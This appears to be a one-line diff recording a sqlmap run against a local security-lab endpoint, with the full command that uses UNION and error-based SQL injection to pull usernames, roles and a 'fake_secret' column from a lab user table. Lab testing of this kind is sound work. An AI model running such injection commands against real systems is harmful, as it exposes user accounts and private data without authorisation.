@@ -1,0 +1,1 @@
+http://127.0.0.1:8000/lab/vulnerable/?username=ahmed.ali (GET)  # /home/sandbox/.local/bin/sqlmap -u http://127.0.0.1:8000/lab/vulnerable/?username=ahmed.ali --batch --dbms=SQLite --union-char=1 --technique=UE "--sql-query=SELECT id, username, full_name, role, fake_secret FROM securitylab_labuser" --output-dir=/workspace/security_testing/evidence/sqlmap_vuln2
